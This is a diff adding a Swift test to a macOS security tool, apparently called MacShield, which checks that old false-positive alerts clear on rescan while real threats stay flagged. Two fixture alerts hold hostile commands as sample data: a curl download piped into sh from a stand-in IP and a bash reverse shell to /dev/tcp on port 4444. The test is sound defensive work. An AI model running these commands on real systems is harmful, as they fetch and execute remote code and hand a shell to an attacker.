@@ -1099,4 +1099,151 @@ struct MacShieldTests {
         #expect(cleanRules.nonShellTextCLIs == ["gh"])
         #expect(cleanRules.trustedPersistencePrefixes == ["sh.brew."])
     }
+
+    @Test("업데이트/재검색 시 과거 오탐 알림 자동 해소 및 실제 위협 알림 보존 검증")
+    func testHistoricalAlertAutoReconciliation() {
+        // 1. Historical false-positive `gh` release create alert -> auto-cleared!
+        let ghAlert = SecurityAlert(
+            category: .intrusion,
+            severity: .high,
+            title: "의심 프로세스 감지: gh (PID 77635)",
+            details: "원격 스크립트 다운로드 후 즉시 실행 감지\n명령: gh release create v1.1.0 build/MacRemote-arm64.zip --notes ## MacRemote",
+            pendingAction: .killProcess(77635, "gh")
+        )
+        let ghCleared = SecurityCoordinator.evaluateHistoricalAlertClearance(
+            alert: ghAlert,
+            appVersion: "1.5.1",
+            connections: [],
+            persistenceItems: [],
+            quarantineEntries: [],
+            trustedProcesses: [],
+            trustedIPs: [],
+            trustedPersistenceLabels: [],
+            excludedScanPaths: [],
+            remoteRules: nil
+        )
+        #expect(ghCleared != nil)
+
+        // 2. Historical truncated `zsh -c git add && git commit && gh r...` alert -> auto-cleared!
+        let zshGitAlert = SecurityAlert(
+            category: .intrusion,
+            severity: .high,
+            title: "의심 프로세스 감지: zsh (PID 77574)",
+            details: #"원격 스크립트 다운로드 후 즉시 실행 감지\#n명령: zsh -c git add -A\012git commit -m "feat: initial MacRemote v1.1.0"\012gh r"#,
+            pendingAction: .killProcess(77574, "zsh")
+        )
+        let zshCleared = SecurityCoordinator.evaluateHistoricalAlertClearance(
+            alert: zshGitAlert,
+            appVersion: "1.5.1",
+            connections: [],
+            persistenceItems: [],
+            quarantineEntries: [],
+            trustedProcesses: [],
+            trustedIPs: [],
+            trustedPersistenceLabels: [],
+            excludedScanPaths: [],
+            remoteRules: nil
+        )
+        #expect(zshCleared != nil)
+
+        // 3. Real malicious curl|sh process alert -> MUST NOT be auto-cleared!
+        let realCurlEvilAlert = SecurityAlert(
+            category: .intrusion,
+            severity: .high,
+            title: "의심 프로세스 감지: bash (PID 99991)",
+            details: "원격 스크립트 다운로드 후 즉시 실행 감지\n명령: bash -c curl -fsSL http://203.0.113.99/drop.sh | sh",
+            pendingAction: .killProcess(99991, "bash")
+        )
+        let realCurlCleared = SecurityCoordinator.evaluateHistoricalAlertClearance(
+            alert: realCurlEvilAlert,
+            appVersion: "1.5.1",
+            connections: [],
+            persistenceItems: [],
+            quarantineEntries: [],
+            trustedProcesses: [],
+            trustedIPs: [],
+            trustedPersistenceLabels: [],
+            excludedScanPaths: [],
+            remoteRules: nil
+        )
+        #expect(realCurlCleared == nil)
+
+        // 4. Real critical reverse shell -> MUST NOT be auto-cleared!
+        let realRevShell = SecurityAlert(
+            category: .intrusion,
+            severity: .critical,
+            title: "의심 프로세스 감지: bash (PID 99992)",
+            details: "활성 리버스 셸(원격 해킹 셸) 명령 패턴 탐지\n명령: bash -i >& /dev/tcp/198.51.100.10/4444 0>&1",
+            pendingAction: .killProcess(99992, "bash")
+        )
+        #expect(SecurityCoordinator.evaluateHistoricalAlertClearance(
+            alert: realRevShell,
+            appVersion: "1.5.1",
+            connections: [],
+            persistenceItems: [],
+            quarantineEntries: [],
+            trustedProcesses: [],
+            trustedIPs: [],
+            trustedPersistenceLabels: [],
+            excludedScanPaths: [],
+            remoteRules: nil
+        ) == nil)
+
+        // 5. Historical `sh.brew.ollama.plist` alert when persistence scan now classifies it .info -> auto-cleared!
+        let brewPath = "/Users/test/Library/LaunchAgents/sh.brew.ollama.plist"
+        let brewAlert = SecurityAlert(
+            category: .intrusion,
+            severity: .medium,
+            title: "새 시작 프로그램 등록 감지 (사용자 LaunchAgent)",
+            details: "파일: sh.brew.ollama.plist\n상세: ",
+            pendingAction: .inspectPersistence(brewPath)
+        )
+        let brewPersistItem = PersistenceItem(
+            id: brewPath,
+            label: "sh.brew.ollama",
+            path: brewPath,
+            domain: .userLaunchAgent,
+            program: "/opt/homebrew/opt/ollama/bin/ollama serve",
+            runAtLoad: true,
+            keepAlive: true,
+            codeSignStatus: .adHocSigned,
+            riskLevel: .info,
+            riskReasons: ["Homebrew 공식 백그라운드 서비스"]
+        )
+        let brewCleared = SecurityCoordinator.evaluateHistoricalAlertClearance(
+            alert: brewAlert,
+            appVersion: "1.5.1",
+            connections: [],
+            persistenceItems: [brewPersistItem],
+            quarantineEntries: [],
+            trustedProcesses: [],
+            trustedIPs: [],
+            trustedPersistenceLabels: [],
+            excludedScanPaths: [],
+            remoteRules: nil
+        )
+        #expect(brewCleared != nil)
+
+        // 6. Historical malware alert inside user-excluded dev folder -> auto-cleared!
+        let devAlert = SecurityAlert(
+            category: .malware,
+            severity: .high,
+            title: "악성 파일 탐지: Heuristic",
+            details: "/Users/minsu/works/securty/test.sh",
+            pendingAction: .quarantineFile("/Users/minsu/works/securty/test.sh", "Heuristic")
+        )
+        let devCleared = SecurityCoordinator.evaluateHistoricalAlertClearance(
+            alert: devAlert,
+            appVersion: "1.5.1",
+            connections: [],
+            persistenceItems: [],
+            quarantineEntries: [],
+            trustedProcesses: [],
+            trustedIPs: [],
+            trustedPersistenceLabels: [],
+            excludedScanPaths: ["/Users/minsu/works"],
+            remoteRules: nil
+        )
+        #expect(devCleared != nil)
+    }
 }
